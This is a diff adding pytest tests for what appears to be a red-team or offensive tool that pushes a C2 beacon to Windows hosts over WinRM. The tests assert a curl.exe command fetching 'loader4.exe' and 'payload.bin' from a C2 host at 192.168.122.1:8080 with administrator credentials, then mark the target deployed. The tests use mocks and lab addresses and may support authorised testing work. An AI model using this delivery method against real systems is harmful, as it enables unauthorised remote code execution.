@@ -619,3 +619,42 @@ class TestC2Preflight:
         lines = []
         assert lazy_handoff._ensure_c2_for_handoff({}, lines.append) is False
         assert any("preflight failed" in line for line in lines)
+
+
+def test_winrm_delivery_uses_bind_address_and_marks_deployed(tmp_path, monkeypatch):
+    """The WinRM path fetches the loader from the C2 bind address and verifies."""
+    calls = []
+
+    def fake_exec(target, user, password, command, timeout):
+        calls.append(command)
+        if "tasklist" in command:
+            return True, "Image Name\nloader4.exe"
+        return True, "Executed command"
+
+    monkeypatch.setattr(lazy_handoff, "_winrm_exec", fake_exec)
+    payload = {
+        "start_user": "Administrator",
+        "start_pass": "DomainAdminPassword.",
+        "c2_bind_address": "192.168.122.1",
+        "http_port": 8080,
+        "c2_port": 4444,
+    }
+    ok = lazy_handoff._deploy_windows_beacon_winrm(payload, lambda text: None, tmp_path, "192.168.56.10")
+    assert ok is True
+    assert len(calls) == 2
+    fetch = calls[0]
+    assert "http://192.168.122.1:8080/s/loader4.exe" in fetch
+    assert "SkipCertificateCheck" not in fetch
+    assert "curl.exe" in fetch
+    assert "/s/payload.bin" in fetch
+    assert lazy_handoff._marker_path("192.168.56.10", tmp_path).is_file()
+    state = json.loads(lazy_handoff._marker_path("192.168.56.10", tmp_path).read_text())
+    assert state["status"] == "deployed"
+
+
+def test_winrm_delivery_falls_back_without_credentials(tmp_path, monkeypatch):
+    """Missing credentials keep the operator-guidance contract."""
+    monkeypatch.setattr(lazy_handoff, "_handoff_credentials", lambda payload: ("", ""))
+    payload = {"c2_bind_address": "192.168.122.1"}
+    ok = lazy_handoff._deploy_windows_beacon_winrm(payload, lambda text: None, tmp_path, "192.168.56.10")
+    assert ok is False
